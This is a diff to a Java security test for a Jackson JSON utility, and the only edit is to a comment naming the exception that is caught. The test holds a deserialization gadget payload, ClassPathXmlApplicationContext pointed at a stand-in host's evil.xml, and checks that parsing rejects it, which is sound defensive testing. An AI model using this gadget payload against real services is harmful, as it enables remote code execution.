@@ -33,7 +33,7 @@ class JacksonUtilSecurityTest {
         String malicious = "[\"org.springframework.context.support.ClassPathXmlApplicationContext\","
                 + " \"http://attacker/evil.xml\"]";
 
-        // parseObject 捕获 InvalidTypeIdException(JsonProcessingException) 返回 null，即被拒绝
+        // parseObject 捕获 InvalidTypeIdException(JacksonException) 返回 null，即被拒绝
         Object result = JacksonUtil.parseObject(malicious, Object.class);
 
         assertThat(result).isNull();
